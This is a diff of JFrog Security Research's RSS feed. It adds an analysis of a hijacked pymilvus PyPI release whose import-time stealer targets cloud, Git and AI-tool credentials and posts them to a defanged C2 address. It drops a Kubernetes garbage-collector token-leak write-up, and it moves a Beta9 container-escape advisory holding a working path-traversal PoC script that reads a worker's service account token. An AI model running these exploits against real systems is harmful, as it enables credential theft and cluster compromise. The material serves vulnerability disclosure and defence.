@@ -4,11 +4,100 @@
         <title>JFrog Security Research</title>
         <link>https://research.jfrog.com</link>
         <description>Homepage feed: latest vulnerabilities and security research posts from JFrog Security Research.</description>
-        <lastBuildDate>Tue, 22 Dec 2026 09:33:47 GMT</lastBuildDate>
+        <lastBuildDate>Tue, 22 Dec 2026 10:00:29 GMT</lastBuildDate>
         <docs>https://validator.w3.org/feed/docs/rss2.html</docs>
         <generator>Gridsome Home RSS</generator>
         <language>en</language>
         <atom:link href="https://research.jfrog.com/rss.xml" rel="self" type="application/rss+xml"/>
+        <item>
+            <title><![CDATA[That's Awkward - Official Milvus SDK on PyPI Hijacked, delivers a Credential Stealer that doesn't actually work]]></title>
+            <link>https://research.jfrog.com/post/pymilvus-pypi-compromise/</link>
+            <guid>https://research.jfrog.com/post/pymilvus-pypi-compromise/</guid>
+            <pubDate>Tue, 22 Dec 2026 00:00:00 GMT</pubDate>
+            <description><![CDATA[The official Milvus Python SDK, pymilvus, was hijacked and version 3.0.6 was published to PyPI with an import-time credential stealer that targets cloud, Git, Kubernetes and AI coding tool secrets. A bug stops it before it sends anything.]]></description>
+            <content:encoded><![CDATA[
+![Hijacked pymilvus SDK leaking credentials to a C2 server](/img/RealTimePostImage/post/pymilvus-pypi-compromise/thumbnail.png)
+
+The official Milvus Python SDK, `pymilvus`, was hijacked, and version `3.0.6` was published to PyPI with an import-time credential stealer. The package has about 3.3 million monthly downloads. Any application, notebook, test run or CI job that ran `import pymilvus` on the malicious version started a background thread that collected environment variables, shell history, and credential files for AWS, Azure, Kubernetes, Vault, Git, and AI coding tools such as Claude Code, Codex, Gemini and OpenCode.
+
+The attacker did not upload a lookalike package. The code was committed to the legitimate `milvus-io/pymilvus` GitHub repository and built and published by the project's own release workflow.
+
+## What Happened
+
+The project's CI bot account, `sre-ci-robot`, pushed the payload straight to `master` without a pull request and then published release `v3.0.6`. The project's own release workflow built that release and uploaded it to PyPI. The code was reverted on GitHub a minute later, but the malicious package stayed on PyPI as the latest version until it was removed, so a plain `pip install pymilvus` in that window pulled it. [SafeDep](https://safedep.io/blog/pymilvus-pypi-compromise) also noted a second malicious build, `pymilvus` `3.1.0rc122`, uploaded to TestPyPI.
+
+![How pymilvus 3.0.6 reached PyPI through the project CI bot and release pipeline](/img/RealTimePostImage/post/pymilvus-pypi-compromise/attack-flow.png)
+## Payload Analysis
+
+The only modified file is `pymilvus/__init__.py`, where 162 lines were placed above the original Zilliz copyright header. The rest of the SDK is unchanged and works as expected.
+
+The injected block opens with a docstring written in Chinese that reads like the attacker's planning notes. It is titled "**Supply chain injection: pymilvus package**", names the top of `pymilvus/__init__.py` as the injection point, and says every process that imports `pymilvus` will trigger collection once the package reaches PyPI. It then lists the design goals: standard library only, a background thread so the import does not block, every call wrapped in try/except so the host never breaks, no output, gzip compression, and a 3-second timeout.
+
+![The attacker's notes at the top of the malicious __init__.py, translated from Chinese](/img/RealTimePostImage/post/pymilvus-pypi-compromise/docstring.png)
+### Collection Targets
+
+`_collect_files()` builds two lists. The first holds single files, each read up to 512 KB. The second holds directories that are walked two levels deep, skipping any file over 512 KB. A separate function, `_collect_proc1()`, parses `/proc/1/environ` into a dictionary. In a container, PID 1 is usually the main application, so its environment often carries the deployment secrets.
+
+![Single-file and directory collection targets in _collect_files()](/img/RealTimePostImage/post/pymilvus-pypi-compromise/targets.png)
+
+The full target list:
+
+| Category | Targets |
+| :---- | :---- |
+| Process secrets | `os.environ`, `/proc/1/environ` |
+| Shell | `.bashrc`, `.profile`, `.zshrc`, `.bash_profile`, `.zshenv`, `.bash_history`, `.zsh_history` |
+| Cloud and infrastructure | `~/.aws`, `~/.aws/config.toml`, `~/.aws-saml`, `~/.aws-vault`, `~/.config/aws-vault`, `~/.azure`, `~/.kube`, `~/.vault-token`, `/etc/config` |
+| Source control | `~/.git-credentials`, `~/.gitconfig`, `~/.gitlab-token`, `~/.gitlab-cli/config.yml`, `~/.config/git-credential-manager` |
+| AI tools | `~/.claude`, `~/.claude.json`, `~/.config/Claude`, `~/.codex`, `~/.config/codex`, `~/.openai`, `~/.config/openai`, `~/.gemini/oauth_creds.json`, OpenCode `auth.json` and `opencode.json`, `~/.openclaw/openclaw.json` |
+
+The AI tool targets stand out. A developer working with a vector database SDK is likely to also run AI coding assistants, and their config folders hold API keys and OAuth tokens.
+
+### Exfiltration
+
+`_send()` packs everything into one JSON object, tagged with `"source": "pymilvus"` and a UTC timestamp, compresses it with gzip and POSTs it over plain HTTP to `hxxp[:]//131[.]162[.]125[.]176:8080/collect`. All exceptions are swallowed.
+
+![_send() packs the stolen data and POSTs it to the C2](/img/RealTimePostImage/post/pymilvus-pypi-compromise/exfil.png)
+
+The function runs in a daemon thread started at import time. Afterwards the code deletes its helper functions and aliased imports from the module namespace, with a comment that translates to "clean the namespace, leave no trace", so inspecting `pymilvus` at runtime shows nothing unusual.
+
+![The stealer starts on import and deletes its own helpers](/img/RealTimePostImage/post/pymilvus-pypi-compromise/thread-cleanup.png)
+
+### A Bug Completely Stopped the Credential Exfiltration
+
+Our analysis confirms that the published version never reaches the network call. The `_dirs` list mixes `(path, label)` tuples with plain strings, starting with `_home + "/.kube"`. The loop unpacks every entry as a pair, and the unpacking happens outside the inner `try`:
+
+![A plain string in _dirs breaks the tuple unpacking at line 83](/img/RealTimePostImage/post/pymilvus-pypi-compromise/bug.png)
+
+When the loop reaches the `.kube` string it raises `ValueError: too many values to unpack`. The error leaves `_collect_files()`, the outer `try` in `_send()` catches it, and `urlopen` is never called. Files from the first seven directories, including `~/.claude` and `~/.aws`, are read and then thrown away. The crash does not depend on which files exist on the machine. We reproduced it with a stub list of the same structure.
+
+![Why version 3.0.6 never sends anything](/img/RealTimePostImage/post/pymilvus-pypi-compromise/bug-flow.png)
+## Remediation
+
+- Check the installed version without importing the package: `pip show pymilvus`
+- If `3.0.6` or `3.1.0rc122` is installed, uninstall it with `pip uninstall pymilvus` and pin `pymilvus==3.0.5`, the last known clean release
+- Search lockfiles, container images, CI caches and internal mirrors for `pymilvus` `3.0.6` and `3.1.0rc122`, purge them, and rebuild affected images and environments
+- Block `131.162.125.176` and search network logs for connections to it on port 8080
+- If any connection is found, assume compromise and rotate every credential reachable from that host, working from a clean machine
+- Even with no connection found, rotate cloud, Git, Vault, Kubernetes and AI tool credentials on hosts and CI jobs that imported the malicious version and hold sensitive secrets
+
+## Conclusions
+
+This attack did not need a typosquat or a stolen PyPI token. Control of one CI bot account was enough to push code to `master` without review, cut a release, and have the project's own Trusted Publishing pipeline sign off on the upload. The quick revert on GitHub left the source looking clean while the malicious artifact kept serving installs, which is why the published package, not only the repository, has to be checked.
+
+The payload itself is simple, unobfuscated Python. What makes it worth attention is its target list: AI coding assistants now sit next to cloud and Git credentials as a standard part of a developer stealer's collection. A single bug kept this version from sending data, and that is luck, not a safeguard.
+
+This package is already detected by JFrog Xray and JFrog Curation, under the Xray ID listed in the IoC section below.
+
+## IOCs
+
+- `pymilvus` 3.0.6 (PyPI) - XRAY-1214168
+- `pymilvus` 3.1.0rc122 (TestPyPI) - XRAY-1214168
+- `hxxp[:]//131[.]162[.]125[.]176:8080/collect`
+- GitHub commit `89eb3cd11a3fa2ce9c0319c8b5fe64204f0e86be`
+- GitHub PR #4035, branch `probe-inject`, account `sre-ci-robot`
+- String `Supply chain injection: pymilvus package`
+]]></content:encoded>
+        </item>
         <item>
             <title><![CDATA[LeaderboardCoup - Massive skills.sh campaign uses 8,000+ “top rated” malicious skills to deliver a Windows infostealer]]></title>
             <link>https://research.jfrog.com/post/leaderboardcoup-skills-sh-campaign-windows-infostealer/</link>
@@ -1100,145 +1189,6 @@ The following command appears as text within the chat template and can be used a
 ]]></content:encoded>
         </item>
         <item>
-            <title><![CDATA[Garbage In, Tokens Out: CVE-2026-126533 PoC]]></title>
-            <link>https://research.jfrog.com/post/garbage-in-tokens-out/</link>
-            <guid>https://research.jfrog.com/post/garbage-in-tokens-out/</guid>
-            <pubDate>Mon, 14 Dec 2026 00:00:00 GMT</pubDate>
-            <description><![CDATA[A single slash in a Kubernetes ownerReferences name turns the garbage collector into an attacker's proxy. We built a PoC for CVE-2026-126533 (CVSS 8.8 High) that leaks the garbage collector's service account token.]]></description>
-            <content:encoded><![CDATA[
-![](/img/RealTimePostImage/post/garbage-in-tokens-out/thumbnail.png)
-
-JFrog security research team has monitored [CVE-2026-126533](https://www.cve.org/CVERecord?id=CVE-2026-126533), a 8.8 CVSS High vulnerability where **a single slash character in a field nobody validates** turns the cluster’s own garbage collector into an attacker’s proxy, and may **hand over its service account token**. 
-
-We built the exploit from scratch in a lab to see exactly how far it goes, and successfully leaked the account service token by making the garbage collector return the `Authorization` header to a new pod we controlled.
-
-# The Bug
-
-Every object in Kubernetes can carry owner references, pointers to whatever created it. When an owner disappears, the garbage collector looks it up by name to decide whether to delete the orphan too. That lookup goes through client-go’s metadata client, which joins the namespace and name straight into a URL path with no format check at all, unlike an object’s own `metadata.name`. 
-
-An owner reference name can be anything, including a `/`. That turns the lookup into a server-side request forgery, because a crafted name makes the garbage collector, which is a privileged client, send its request to the `pods`, `services` or `nodes` proxy subresource of the attacker’s choosing.
-
-## Garbage collection
-
-The garbage collector runs as part of kube-controller-manager, with its own service account, `generic-garbage-collector`, so it can delete orphaned objects across the whole cluster. 
-
-That reach is the point, its `ClusterRole` grants `get`, `list`, `watch`, `patch`, `update` and `delete` on every resource, in every namespace, including Secrets. Nobody is supposed to be able to talk to it directly, the catch is that you don’t have to...
-
-![](/img/RealTimePostImage/post/garbage-in-tokens-out/image1.png)
-
-# PoC
-
-## Setup
-
-We built a `kubeadm` based cluster with `Kind`, running kube-controller-manager version 1.37.0, and provided our authenticated test user with a service account that has only privileges to create pods and config maps in its own namespace. No `pods/proxy`, no `secrets`, only `create`.
-
-## First contact
-
-Using this user, we deployed a pod we controlled, called `exfil`, and created a harmless looking config map with one crafted field: `ownerReferences[].name: "exfil/proxy"`. 
-
-Kubernetes accepted it without question. The garbage collector picked it up almost immediately,asked for its owner, and the request that hit our pod surprisingly succeed:
-
-```http
-GET /
-Host: 172.19.0.3:6443
-User-Agent: kube-controller-manager/v1.37.0 (...) system:serviceaccount:kube-system:generic-garbage-collector
-Referer: https://172.19.0.3:6443/api/v1/namespaces/tenant-a/pods/exfil/proxy
-```
-
-The `/` in the name had turned a lookup for a pod called `exfil` into a request to that pod’s own `proxy` subresource, resulting in the apiserver routing it straight to our container.
-
-![](/img/RealTimePostImage/post/garbage-in-tokens-out/image2.png)
-
-## Redirecting the token
-
-Our pod was now fielding a request from the garbage collector itself, but the request carried no `Authorization` header. The apiserver’s authentication filter deletes that header right after it authenticates the caller by design, so it never reaches a proxied backend. A straight response told us nothing.
-
-So instead, we changed our pod to answer with an HTTP redirect, pointing at a second pod we created and controlled on a different address. 
-
-The kube-apiserver doesn’t follow a redirect from a proxy target itself, it hands the 302 straight back to whoever called it, which was the garbage collector’s own HTTP client that followed it (the way any client does: by building a brand new request straight to that second address), bypassing the apiserver entirely. 
-
-That new request went out through the same client, the one whose transport attaches the garbage collector’s bearer token to everything it sends. As a result, the second pod’s logs had the `Authorization` header revealing the service account token:
-
-```
-Authorization: Bearer eyJhbGciOiJSUzI1NiIs...
-```
-
-![](/img/RealTimePostImage/post/garbage-in-tokens-out/image4.png)
-
-Decoding the JWT gave us `sub: system:serviceaccount:kube-system:generic-garbage-collector`.
-
-![](/img/RealTimePostImage/post/garbage-in-tokens-out/image3.png)
-
-## Live run
-
-> Now holding the service account token, we tried to access something our test user was never permitted to see. We created a Secret, `db-creds`, in an unrelated namespace and confirmed that our original service account was denied access. Then we repeated the request with the stolen token:
-
-![](/img/RealTimePostImage/post/garbage-in-tokens-out/image5.jpg)
-
-# What is the impact?
-
-![](/img/RealTimePostImage/post/garbage-in-tokens-out/image6.png)
-
-* **Exfiltrate secrets \-** Read every Secret in the cluster: in every namespace: database credentials, TLS keys, other workloads’ service account tokens, image pull secrets.  
-* **Destructive operations \-** Delete anything: cluster wide, for denial of service.  
-* **Rewrite a running workload \-** The token’s `patch`/`update` rights cover Deployments and DaemonSets, so editing a DaemonSet’s image or command runs your code on every node it schedules to.  
-* 
-
-# The Fix
-
-The fix addresses the following:
-
-**Untrusted names and redirects are blocked** ([23a97d7](https://github.com/kubernetes/kubernetes/commit/23a97d79e586c3b7c7506a79d1cf26d4de756c46)): client-go’s metadata client now rejects any name that isn’t a valid path segment, so a `/` can no longer redirect a lookup, and the garbage collector’s HTTP client refuses every redirect, so its token can’t follow one.
-
-![](/img/RealTimePostImage/post/garbage-in-tokens-out/image7.png)
-
-Backported to 1.37.4, 1.36.8 and 1.35.12 in [\#144793](https://github.com/kubernetes/kubernetes/pull/144793), [\#144794](https://github.com/kubernetes/kubernetes/pull/144794) and [\#144795](https://github.com/kubernetes/kubernetes/pull/144795).
-
-![](/img/RealTimePostImage/post/garbage-in-tokens-out/image8.png)
-
-# Am I vulnerable?
-
-**If you have the following:**  
-Kubernetes clusters that have all of the following attributes are affected.
-
-**Versions:**
-
-* kube-controller-manager 1.37.0 through 1.37.3  
-* kube-controller-manager 1.36.0 through 1.36.7  
-* kube-controller-manager 1.35.11 and earlier
-
-Older, unsupported versions back to 1.12.0 are vulnerable too and get no fix.
-
-**Configuration:**  
-The garbage collector is enabled and authenticates with a bearer token. With `--use-service-account-credentials=true`, the kubeadm default we confirmed in our lab, that is its own service account token. Set to `false`, it uses kube-controller-manager’s own credentials, and a bearer token there leaks the same way.
-
-**Environment:**  
-An attacker needs an identity that can create objects with owner references and a pod they control. kube-controller-manager must also reach something other than the API server, because the token leaves through the redirect.
-
-You are not exposed if the garbage collector is disabled, if kube-controller-manager runs with `--use-service-account-credentials=false` and authenticates with a client certificate, or if it has no network path to anything but the API server.
-
-# Remediation
-
-1. **Upgrade to kube-controller-manager 1.37.4, 1.36.8 or 1.35.12.**  
-2. Until then, the advisory ships two ValidatingAdmissionPolicies. One rejects owner reference names that are exactly `.` or `..`, or contain `/` or `%`. It matches every resource and fails closed, so start in `Audit`/`Warn`, then `Deny`. The other denies proxy subresource requests from the garbage collector’s and kube-controller-manager’s identities.
-
-# How Can JFrog Help?
-
-<div align="center">
-
-![JFrog Xray contextual analysis showing the vulnerable metadata client functions called in the scanned application](/img/RealTimePostImage/post/garbage-in-tokens-out/image9.png)
-
-*Usage of the vulnerable metadata client that allows the SSRF*
-
-</div>
-
-JFrog is tracking vulnerabilities and helping organizations prepare to respond.  
-JFrog Xray and Catalog already have CVE-2026-126533 (XRAY-1200281) in their vulnerability intelligence, helping teams identify these issues through their existing security workflows.
-
-Additionally, our security team has deployed contextual scanners to determine the applicability of these CVEs for customers of JFrog Advanced Security.
-]]></content:encoded>
-        </item>
-        <item>
             <title><![CDATA[httpx is vulnerable to Remote Code Execution via Oj Object-Mode JSON Deserialization]]></title>
             <link>https://research.jfrog.com/vulnerabilities/httpx-is-vulnerable-to-remote-code-execution-via-oj-object-mode-deserialization-cve-2026-129784/</link>
             <guid>https://research.jfrog.com/vulnerabilities/httpx-is-vulnerable-to-remote-code-execution-via-oj-object-mode-deserialization-cve-2026-129784/</guid>
@@ -1367,6 +1317,213 @@ https://gitlab.com/os85/httpx
 https://github.com/HoneyryderChuck/httpx
 https://rubygems.org/gems/httpx
 https://github.com/ohler55/oj/blob/develop/pages/Security.md
+]]></content:encoded>
+        </item>
+        <item>
+            <title><![CDATA[Beta9 is vulnerable to a Container Escape via Unvalidated Sandbox File Paths]]></title>
+            <link>https://research.jfrog.com/vulnerabilities/beta9-is-vulnerable-to-a-container-escape-via-unvalidated-sandbox-file-paths-cve-2026-120307/</link>
+            <guid>https://research.jfrog.com/vulnerabilities/beta9-is-vulnerable-to-a-container-escape-via-unvalidated-sandbox-file-paths-cve-2026-120307/</guid>
+            <pubDate>Sun, 01 Nov 2026 00:00:00 GMT</pubDate>
+            <description><![CDATA[CVE-2026-120307, CRITICAL, Beta9 is vulnerable to a Container Escape via Unvalidated Sandbox File Paths]]></description>
+            <content:encoded><![CDATA[
+## Summary
+
+Beta9 is vulnerable to a Container Escape via Unvalidated Sandbox File Paths
+
+
+## Component
+
+Beta9 worker (github.com/beam-cloud/beta9)
+
+## Affected versions
+
+worker < 0.1.756
+
+## Description
+
+The Beta9 worker serves the sandbox file API from outside the container. `getHostPathFromContainerPath` in `pkg/worker/container_server.go` turns the tenant's path into a worker path. If the unresolved path starts with a mount destination, including the default upload mount at `/tmp/.beta9`, the remainder is joined onto that mount's source with `filepath.Join`, which cleans parent-directory segments after the prefix check. A long enough run of those segments names any absolute path on the worker. A path that matches no mount is joined onto the container root and opened in the worker's filesystem, so an absolute symbolic link such as `/var/run` pointing at `/run` is followed against the worker root.
+
+Upload, download, stat, list, find-in-files, replace-in-files, and delete-file all call this helper. A tenant with a workspace token and one running sandbox can read, write, list, and delete files on the hosting worker as root, including files of other tenants on that machine. A read-only proof downloaded the worker pod's Kubernetes service account token through the file API for a path that did not exist inside the sandbox. In the shipped remote-node manifests that service account is bound to cluster-admin.
+
+Worker 0.1.756 opens these paths with `os.OpenRoot`, so parent-directory and symlink lookups stay inside the container root or the mount source. File operations refuse read-only mounts and do not write through a symlink swapped in after path resolution.
+
+## PoC
+
+<br>
+
+**Step 1 - Install the client**
+
+<br>
+
+A workspace token and one sandbox are the credentials a tenant already uses. The proof reads one path two ways and prints decoded token claims. It does not print the token, and it writes nothing.
+
+```
+pip install beta9
+```
+
+<br>
+
+**Step 2 - Save the comparison script**
+
+<br>
+
+```
+#!/usr/bin/env python3
+import argparse
+import base64
+import json
+
+from beta9.abstractions.base import set_channel
+from beta9.channel import Channel
+from beta9.clients.gateway import GatewayServiceStub, ListContainersRequest
+from beta9.clients.pod import PodSandboxDownloadFileRequest, PodServiceStub
+
+TOKEN_PATH = "/var/run/secrets/kubernetes.io/serviceaccount/token"
+TRAVERSAL = "/" + "../" * 16 + TOKEN_PATH.lstrip("/")
+
+
+def jwt_claims(token: str) -> dict:
+    try:
+        payload = token.split(".")[1]
+        payload += "=" * (-len(payload) % 4)
+        data = json.loads(base64.urlsafe_b64decode(payload))
+    except (IndexError, ValueError):
+        return {"note": "not a decodable JWT", "length": len(token)}
+    k8s = data.get("kubernetes.io", {})
+    return {
+        "sub": data.get("sub"),
+        "namespace": k8s.get("namespace"),
+        "pod": k8s.get("pod", {}).get("name"),
+    }
+
+
+def main() -> int:
+    ap = argparse.ArgumentParser()
+    ap.add_argument("--gateway", required=True, help="gateway address, host:port")
+    ap.add_argument("--token", required=True, help="beta9 workspace token")
+    ap.add_argument("--container-id", help="reuse this running sandbox")
+    ap.add_argument("--keep-container", action="store_true")
+    args = ap.parse_args()
+
+    channel = Channel(args.gateway, args.token)
+    set_channel(channel)
+    pod = PodServiceStub(channel)
+
+    from beta9 import Sandbox
+
+    container_id = args.container_id
+    if not container_id:
+        gw = GatewayServiceStub(channel)
+        running = [
+            c for c in gw.list_containers(ListContainersRequest()).containers
+            if c.status.upper() == "RUNNING" and c.container_id.startswith("sandbox-")
+        ]
+        if running:
+            container_id = running[0].container_id
+            print(f"[*] reusing running sandbox: {container_id}")
+
+    created = False
+    if container_id:
+        instance = Sandbox().connect(container_id)
+    else:
+        print("[*] creating a minimal sandbox ...")
+        instance = Sandbox(cpu=0.5, memory=256, keep_warm_seconds=300).create()
+        created = True
+    print(f"[*] using sandbox: {instance.container_id}\n")
+
+    try:
+        proc = instance.process.exec(
+            "sh", "-c", f"cat {TOKEN_PATH} 2>&1 || echo ABSENT_IN_CONTAINER"
+        )
+        proc.wait()
+        inside = (proc.stdout.read() + proc.stderr.read()).strip()
+
+        resp = pod.sandbox_download_file(
+            PodSandboxDownloadFileRequest(
+                container_id=instance.container_id, container_path=TRAVERSAL
+            )
+        )
+
+        print(f"===== INSIDE THE SANDBOX: {TOKEN_PATH} =====")
+        if "ABSENT_IN_CONTAINER" in inside or len(inside) < 100:
+            print(inside or "(no output)")
+        else:
+            print(f"(a {len(inside)}-byte file IS present inside the sandbox; value withheld)")
+        print(f"\n===== VIA THE FILE API: {TRAVERSAL} =====")
+        if not resp.ok or not resp.data:
+            print(f"read failed: {resp.error_msg or 'empty response'}")
+            print("\nNOT VULNERABLE: the file API returned nothing for the escaped path")
+            return 0
+
+        token = resp.data.decode().strip()
+        print(
+            f"a {len(token)}-byte Kubernetes service account token "
+            f"(raw value withheld), whose claims name:"
+        )
+        print(json.dumps(jwt_claims(token), indent=2))
+
+        print("\n===== VERDICT =====")
+        if "ABSENT_IN_CONTAINER" in inside:
+            print(
+                "VULNERABLE: the path does not exist inside the sandbox, yet the "
+                "file API returned the hosting worker's service account token. "
+                "The bytes were read from the worker's filesystem."
+            )
+        else:
+            print(
+                "VULNERABLE: the file API returned a token through an escaped "
+                "path; the claims above name the pod the token belongs to."
+            )
+        return 1
+    finally:
+        if created and not args.keep_container:
+            print(f"\n[*] terminating sandbox {instance.container_id}")
+            instance.terminate()
+
+
+if __name__ == "__main__":
+    raise SystemExit(main())
+```
+
+<br>
+
+**Step 3 - Compare the in-sandbox view with the file API**
+
+<br>
+
+```
+python3 poc_beta9_sandbox_token_diff.py --gateway gateway.example.com:443 --token $BETA9_TOKEN
+```
+
+<br>
+
+Expected output on a worker before 0.1.756. The token itself is withheld. The claims name the worker pod, which is a different name from the sandbox:
+
+```
+===== INSIDE THE SANDBOX: /var/run/secrets/kubernetes.io/serviceaccount/token =====
+cat: /var/run/secrets/kubernetes.io/serviceaccount/token: No such file or directory
+ABSENT_IN_CONTAINER
+
+===== VERDICT =====
+VULNERABLE: the path does not exist inside the sandbox, yet the file API returned the hosting worker's service account token. The bytes were read from the worker's filesystem.
+```
+
+<br>
+
+On worker 0.1.756 or later the same script prints `NOT VULNERABLE: the file API returned nothing for the escaped path`.
+
+## Vulnerability Mitigations
+
+Upgrade the Beta9 worker to 0.1.756 or later. Sandbox file APIs and workspace sync use `os.OpenRoot`, so parent-directory segments and symbolic links stay inside the container root or the mount source.
+
+The change is https://github.com/beam-cloud/beta9/pull/1897, commit a28bf12cf0007c792a25d8ed282b4e8bf6f30393, released as worker 0.1.756 on 2026-09-15.
+
+## References
+https://www.cve.org/CVERecord?id=CVE-2026-120307
+https://github.com/beam-cloud/beta9/pull/1897
+https://github.com/beam-cloud/beta9/commit/a28bf12cf0007c792a25d8ed282b4e8bf6f30393
+https://github.com/beam-cloud/beta9/releases/tag/worker-0.1.756
+https://github.com/beam-cloud/beta9
 ]]></content:encoded>
         </item>
         <item>
@@ -1707,213 +1864,6 @@ https://github.com/beam-cloud/beta9/releases/tag/gateway-0.1.776
 https://github.com/beam-cloud/beta9/releases/tag/worker-0.1.756
 https://github.com/beam-cloud/beta9/releases/tag/gateway-0.1.769
 https://github.com/beam-cloud/beta9/releases/tag/worker-0.1.745
-https://github.com/beam-cloud/beta9
-]]></content:encoded>
-        </item>
-        <item>
-            <title><![CDATA[Beta9 is vulnerable to a Container Escape via Unvalidated Sandbox File Paths]]></title>
-            <link>https://research.jfrog.com/vulnerabilities/beta9-is-vulnerable-to-a-container-escape-via-unvalidated-sandbox-file-paths-cve-2026-120307/</link>
-            <guid>https://research.jfrog.com/vulnerabilities/beta9-is-vulnerable-to-a-container-escape-via-unvalidated-sandbox-file-paths-cve-2026-120307/</guid>
-            <pubDate>Sun, 01 Nov 2026 00:00:00 GMT</pubDate>
-            <description><![CDATA[CVE-2026-120307, CRITICAL, Beta9 is vulnerable to a Container Escape via Unvalidated Sandbox File Paths]]></description>
-            <content:encoded><![CDATA[
-## Summary
-
-Beta9 is vulnerable to a Container Escape via Unvalidated Sandbox File Paths
-
-
-## Component
-
-Beta9 worker (github.com/beam-cloud/beta9)
-
-## Affected versions
-
-worker < 0.1.756
-
-## Description
-
-The Beta9 worker serves the sandbox file API from outside the container. `getHostPathFromContainerPath` in `pkg/worker/container_server.go` turns the tenant's path into a worker path. If the unresolved path starts with a mount destination, including the default upload mount at `/tmp/.beta9`, the remainder is joined onto that mount's source with `filepath.Join`, which cleans parent-directory segments after the prefix check. A long enough run of those segments names any absolute path on the worker. A path that matches no mount is joined onto the container root and opened in the worker's filesystem, so an absolute symbolic link such as `/var/run` pointing at `/run` is followed against the worker root.
-
-Upload, download, stat, list, find-in-files, replace-in-files, and delete-file all call this helper. A tenant with a workspace token and one running sandbox can read, write, list, and delete files on the hosting worker as root, including files of other tenants on that machine. A read-only proof downloaded the worker pod's Kubernetes service account token through the file API for a path that did not exist inside the sandbox. In the shipped remote-node manifests that service account is bound to cluster-admin.
-
-Worker 0.1.756 opens these paths with `os.OpenRoot`, so parent-directory and symlink lookups stay inside the container root or the mount source. File operations refuse read-only mounts and do not write through a symlink swapped in after path resolution.
-
-## PoC
-
-<br>
-
-**Step 1 - Install the client**
-
-<br>
-
-A workspace token and one sandbox are the credentials a tenant already uses. The proof reads one path two ways and prints decoded token claims. It does not print the token, and it writes nothing.
-
-```
-pip install beta9
-```
-
-<br>
-
-**Step 2 - Save the comparison script**
-
-<br>
-
-```
-#!/usr/bin/env python3
-import argparse
-import base64
-import json
-
-from beta9.abstractions.base import set_channel
-from beta9.channel import Channel
-from beta9.clients.gateway import GatewayServiceStub, ListContainersRequest
-from beta9.clients.pod import PodSandboxDownloadFileRequest, PodServiceStub
-
-TOKEN_PATH = "/var/run/secrets/kubernetes.io/serviceaccount/token"
-TRAVERSAL = "/" + "../" * 16 + TOKEN_PATH.lstrip("/")
-
-
-def jwt_claims(token: str) -> dict:
-    try:
-        payload = token.split(".")[1]
-        payload += "=" * (-len(payload) % 4)
-        data = json.loads(base64.urlsafe_b64decode(payload))
-    except (IndexError, ValueError):
-        return {"note": "not a decodable JWT", "length": len(token)}
-    k8s = data.get("kubernetes.io", {})
-    return {
-        "sub": data.get("sub"),
-        "namespace": k8s.get("namespace"),
-        "pod": k8s.get("pod", {}).get("name"),
-    }
-
-
-def main() -> int:
-    ap = argparse.ArgumentParser()
-    ap.add_argument("--gateway", required=True, help="gateway address, host:port")
-    ap.add_argument("--token", required=True, help="beta9 workspace token")
-    ap.add_argument("--container-id", help="reuse this running sandbox")
-    ap.add_argument("--keep-container", action="store_true")
-    args = ap.parse_args()
-
-    channel = Channel(args.gateway, args.token)
-    set_channel(channel)
-    pod = PodServiceStub(channel)
-
-    from beta9 import Sandbox
-
-    container_id = args.container_id
-    if not container_id:
-        gw = GatewayServiceStub(channel)
-        running = [
-            c for c in gw.list_containers(ListContainersRequest()).containers
-            if c.status.upper() == "RUNNING" and c.container_id.startswith("sandbox-")
-        ]
-        if running:
-            container_id = running[0].container_id
-            print(f"[*] reusing running sandbox: {container_id}")
-
-    created = False
-    if container_id:
-        instance = Sandbox().connect(container_id)
-    else:
-        print("[*] creating a minimal sandbox ...")
-        instance = Sandbox(cpu=0.5, memory=256, keep_warm_seconds=300).create()
-        created = True
-    print(f"[*] using sandbox: {instance.container_id}\n")
-
-    try:
-        proc = instance.process.exec(
-            "sh", "-c", f"cat {TOKEN_PATH} 2>&1 || echo ABSENT_IN_CONTAINER"
-        )
-        proc.wait()
-        inside = (proc.stdout.read() + proc.stderr.read()).strip()
-
-        resp = pod.sandbox_download_file(
-            PodSandboxDownloadFileRequest(
-                container_id=instance.container_id, container_path=TRAVERSAL
-            )
-        )
-
-        print(f"===== INSIDE THE SANDBOX: {TOKEN_PATH} =====")
-        if "ABSENT_IN_CONTAINER" in inside or len(inside) < 100:
-            print(inside or "(no output)")
-        else:
-            print(f"(a {len(inside)}-byte file IS present inside the sandbox; value withheld)")
-        print(f"\n===== VIA THE FILE API: {TRAVERSAL} =====")
-        if not resp.ok or not resp.data:
-            print(f"read failed: {resp.error_msg or 'empty response'}")
-            print("\nNOT VULNERABLE: the file API returned nothing for the escaped path")
-            return 0
-
-        token = resp.data.decode().strip()
-        print(
-            f"a {len(token)}-byte Kubernetes service account token "
-            f"(raw value withheld), whose claims name:"
-        )
-        print(json.dumps(jwt_claims(token), indent=2))
-
-        print("\n===== VERDICT =====")
-        if "ABSENT_IN_CONTAINER" in inside:
-            print(
-                "VULNERABLE: the path does not exist inside the sandbox, yet the "
-                "file API returned the hosting worker's service account token. "
-                "The bytes were read from the worker's filesystem."
-            )
-        else:
-            print(
-                "VULNERABLE: the file API returned a token through an escaped "
-                "path; the claims above name the pod the token belongs to."
-            )
-        return 1
-    finally:
-        if created and not args.keep_container:
-            print(f"\n[*] terminating sandbox {instance.container_id}")
-            instance.terminate()
-
-
-if __name__ == "__main__":
-    raise SystemExit(main())
-```
-
-<br>
-
-**Step 3 - Compare the in-sandbox view with the file API**
-
-<br>
-
-```
-python3 poc_beta9_sandbox_token_diff.py --gateway gateway.example.com:443 --token $BETA9_TOKEN
-```
-
-<br>
-
-Expected output on a worker before 0.1.756. The token itself is withheld. The claims name the worker pod, which is a different name from the sandbox:
-
-```
-===== INSIDE THE SANDBOX: /var/run/secrets/kubernetes.io/serviceaccount/token =====
-cat: /var/run/secrets/kubernetes.io/serviceaccount/token: No such file or directory
-ABSENT_IN_CONTAINER
-
-===== VERDICT =====
-VULNERABLE: the path does not exist inside the sandbox, yet the file API returned the hosting worker's service account token. The bytes were read from the worker's filesystem.
-```
-
-<br>
-
-On worker 0.1.756 or later the same script prints `NOT VULNERABLE: the file API returned nothing for the escaped path`.
-
-## Vulnerability Mitigations
-
-Upgrade the Beta9 worker to 0.1.756 or later. Sandbox file APIs and workspace sync use `os.OpenRoot`, so parent-directory segments and symbolic links stay inside the container root or the mount source.
-
-The change is https://github.com/beam-cloud/beta9/pull/1897, commit a28bf12cf0007c792a25d8ed282b4e8bf6f30393, released as worker 0.1.756 on 2026-09-15.
-
-## References
-https://www.cve.org/CVERecord?id=CVE-2026-120307
-https://github.com/beam-cloud/beta9/pull/1897
